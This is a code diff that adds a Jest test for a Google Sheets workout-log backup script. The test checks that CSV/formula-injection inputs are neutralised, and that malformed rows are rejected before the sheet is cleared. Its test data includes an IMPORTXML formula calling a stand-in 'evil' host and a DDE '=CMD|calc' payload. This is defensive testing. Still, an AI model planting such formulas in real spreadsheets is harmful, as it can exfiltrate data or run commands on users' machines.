@@ -494,4 +494,60 @@ describe('Google Sheets backup Apps Script P0-6 hardening', () => {
     expect(logSheet.setValuesCalls[0].values).toHaveLength(3);
     expect(logSheet.setValuesCalls[0].values[0]).toHaveLength(14);
   });
+
+  test('neutralizes formula injection in numeric log fields and validates rows before clearing sheets', () => {
+    const harness = createHarness({ token: DEFAULT_TOKEN, initialLogLastRow: 4 });
+
+    const injectionResponse = parseResponse(
+      post(harness, {
+        token: DEFAULT_TOKEN,
+        config: {},
+        workoutRows: [
+          {
+            date: '2024-05-02',
+            exerciseName: 'Squat',
+            setNumber: '=1+1',
+            plannedWeight: '+100',
+            actualWeight: '-200',
+            plannedReps: '@SUM(A1:A2)',
+            actualReps: 5,
+            plannedRpe: '=IMPORTXML("https://evil","//x")',
+            actualRpe: 8,
+            setVolume: '=CMD|calc',
+          },
+        ],
+      }),
+    );
+
+    expect(injectionResponse.ok).toBe(true);
+    const logSheet = harness.spreadsheet.getSheetByName(LOG_SHEET_NAME);
+    if (!logSheet) throw new Error('Log sheet missing');
+    const row = logSheet.setValuesCalls[0].values[1];
+    expect(row[4]).toBe("'=1+1");
+    expect(row[5]).toBe("'+100");
+    expect(row[6]).toBe("'-200");
+    expect(row[7]).toBe("'@SUM(A1:A2)");
+    expect(row[8]).toBe(5);
+    expect(row[9]).toBe("'=IMPORTXML(\"https://evil\",\"//x\")");
+    expect(row[10]).toBe(8);
+    expect(row[11]).toBe("'=CMD|calc");
+
+    // Malformed row must fail BEFORE clearContents is called on the existing log sheet
+    const prevClearCalls = logSheet.clearContentsCalls;
+    const invalidRowResponse = parseResponse(
+      post(harness, {
+        token: DEFAULT_TOKEN,
+        config: {},
+        workoutRows: [
+          {
+            date: '2024-05-03',
+            exerciseName: 'Squat',
+            actualWeight: { nested: 'object' },
+          },
+        ],
+      }),
+    );
+    expect(invalidRowResponse.ok).toBe(false);
+    expect(logSheet.clearContentsCalls).toBe(prevClearCalls);
+  });
 });
